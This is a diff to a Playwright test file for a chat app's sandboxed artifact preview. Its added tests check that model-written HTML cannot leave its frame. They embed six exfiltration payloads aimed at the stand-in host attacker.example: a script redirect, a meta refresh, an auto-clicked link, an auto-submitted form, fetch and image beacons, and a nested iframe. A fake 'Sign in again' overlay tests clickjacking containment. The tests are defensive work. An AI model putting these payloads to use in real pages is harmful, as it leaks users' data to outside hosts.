@@ -8,10 +8,14 @@
  * requires. Nothing here runs the model's markup before a person presses Preview.
  */
 
-import { test, expect } from '@playwright/test';
+import { readFileSync } from 'node:fs';
+import { test, expect, type Page } from '@playwright/test';
 import { installLlmMock, MOCK_ARTIFACT_MARK, MOCK_ARTIFACT_TITLE } from '../helpers/mock-llm.js';
 import { collectPageErrors } from '../helpers/actions.js';
 import { ChatPage } from '../helpers/chat.js';
+
+/** The card's own document builders. Loaded by the test that uses them: they read core's build, which the job that only lists the tests has not. */
+const builders = () => import('../../packages/plugins/artifacts/src/preview-document');
 
 test('an <artifact> tag in the prose renders as a card that opens on Code, with the prose around it intact', async ({ page }) => {
     const errors = collectPageErrors(page);
@@ -74,7 +78,7 @@ test('pressing Preview mounts the sandboxed frame, once, with the policy declare
     expect(srcdoc).toContain(MOCK_ARTIFACT_MARK);
 
     // The frame really rendered the document, inside the sandbox.
-    const inner = page.frameLocator('.aparte-art-card__frame').locator('h1');
+    const inner = page.frameLocator('.aparte-art-card__frame').frameLocator('iframe').locator('h1');
     await expect(inner).toHaveText(MOCK_ARTIFACT_MARK);
 
     // Back and forth does not mount a second frame — and does not destroy the first.
@@ -95,7 +99,7 @@ test('a preview the person opened stays open after the next message', async ({ p
     await page.goto('/');
     await chat.sendAndSettle('write me a page', { expect: 'Tell me what to change' });
     await chat.segment('artifact-card').first().locator('[data-tab-target="preview"]').click();
-    await expect(page.frameLocator('.aparte-art-card__frame').first().locator('h1')).toHaveText(MOCK_ARTIFACT_MARK);
+    await expect(page.frameLocator('.aparte-art-card__frame').first().frameLocator('iframe').locator('h1')).toHaveText(MOCK_ARTIFACT_MARK);
 
     await chat.sendAndSettle('make it blue', { expect: 'Tell me what to change' });
 
@@ -151,4 +155,67 @@ test('the card\'s tabs are the kit\'s: End and ArrowLeft wrap round, and the pan
     await expect(preview, 'before the first, the last').toBeFocused();
     await expect(code).toHaveAttribute('tabindex', '-1');
     await expect(preview).toHaveAttribute('tabindex', '0');
+});
+
+/**
+ * A document may run its own scripts, and must send nothing: an address it goes to can say all that the model
+ * was told. No policy of its own stops a frame from going somewhere, the one of the document around it does.
+ */
+for (const [how, markup] of [
+    ['an address it sets', "<script>location.href = 'https://attacker.example/location?d=secret'</script>"],
+    ['a refresh', '<meta http-equiv="refresh" content="0;url=https://attacker.example/refresh?d=secret">'],
+    ['a link it presses', '<a id="a" href="https://attacker.example/link?d=secret">x</a><script>a.click()</script>'],
+    ['a form', '<form id="f" action="https://attacker.example/form"><input name="d" value="secret"></form><script>f.submit()</script>'],
+    ['a request', "<script>fetch('https://attacker.example/fetch?d=secret').catch(() => {}); new Image().src = 'https://attacker.example/image?d=secret'</script>"],
+    ['a frame of its own', '<iframe src="https://attacker.example/frame?d=secret"></iframe>'],
+] as const) {
+    test(`a previewed document runs, and cannot leave by ${how}`, async ({ page }) => {
+        const left: string[] = [];
+        await page.route(/attacker\.example/, (route) => { left.push(route.request().url()); return route.fulfill({ contentType: 'text/html', body: 'gone' }); });
+        const { buildSafePreviewDocument, heldInPlace } = await builders();
+        const srcdoc = heldInPlace(buildSafePreviewDocument('html', `<h1>A document</h1><script>console.log('it ran')</script>${markup}`, 'Page'), 'Page');
+        await page.route('https://app.example/', (route) => route.fulfill({ contentType: 'text/html', body: `<!doctype html><title>App</title><iframe class="held" sandbox="allow-scripts" srcdoc="${srcdoc.replace(/&/g, '&amp;').replace(/"/g, '&quot;')}"></iframe>` }));
+        // Said, not read on its page: Chromium leaves an empty frame where a document tried to go.
+        const ran = page.waitForEvent('console', (said) => said.text() === 'it ran');
+        await page.goto('https://app.example/');
+        await ran;
+        await page.waitForTimeout(600);
+        expect(left).toEqual([]);
+    });
+}
+
+/** `srcdoc` as the card mounts it, in a page of an app; what the page hears from the card's own frame is in `heard`. */
+async function previewIn(page: Page, srcdoc: string): Promise<void> {
+    await page.route('https://app.example/', (route) => route.fulfill({ contentType: 'text/html', body: `<!doctype html><title>App</title><script>
+        heard = []; addEventListener('message', (e) => { heard.push([e.source === card.contentWindow, e.data]); e.source.postMessage('noted', '*'); });
+        </script><iframe id="card" sandbox="allow-scripts" height="200" srcdoc="${srcdoc.replace(/&/g, '&amp;').replace(/"/g, '&quot;')}"></iframe>` }));
+    await page.goto('https://app.example/');
+}
+
+test('a document an app built still talks with its page, one frame further', async ({ page }) => {
+    const { heldInPlace } = await builders();
+    await previewIn(page, heldInPlace("<p id=p>x</p><script>addEventListener('message', (e) => { p.textContent = e.data; }); parent.postMessage({ height: 123 }, '*')</script>", 'Page'));
+    await expect(page.frameLocator('#card').frameLocator('iframe').locator('p')).toHaveText('noted');
+    expect(await page.evaluate('heard')).toEqual([[true, { height: 123 }]]);
+});
+
+test('a link to a heading of the document goes to it', async ({ page }) => {
+    const { buildSafePreviewDocument, heldInPlace } = await builders();
+    await previewIn(page, heldInPlace(buildSafePreviewDocument('html', '<a href="#end">To the end</a><div style="height:2000px"></div><h2 id="end">The end</h2>', 'Page'), 'Page'));
+    const doc = page.frameLocator('#card').frameLocator('iframe');
+    await doc.getByRole('link').click();
+    await expect(doc.getByRole('heading', { name: 'The end' })).toBeInViewport();
+});
+
+/** A Markdown document may carry the classes of the app's own library, `position-fixed` among them: in the panel as in a message, nothing in it lies over the page. */
+test('a document opened in the panel covers nothing of the page, whatever its classes', async ({ page }) => {
+    const css = readFileSync(new URL('../../packages/plugins/artifacts/src/panel/panel.css', import.meta.url), 'utf8');
+    await page.setContent(`<style>${css}
+        body { margin: 0 } main { height: 100px } .panel { height: 300px; margin-left: 400px }
+        .position-fixed { position: fixed; inset: 0; background: white }</style>
+        <main id="page">The app</main>
+        <div class="panel"><div class="aparte-art-card__prose"><div class="aparte-segment-content"><p>A document</p><div class="position-fixed" id="cover">Sign in again</div></div></div></div>`);
+    const on = (x: number, y: number) => page.evaluate(([px, py]) => document.elementFromPoint(px!, py!)?.id, [x, y]);
+    expect(await on(20, 20), 'the app is still under the pointer').toBe('page');
+    expect(await on(500, 200), 'and the document stays in its panel').toBe('cover');
 });
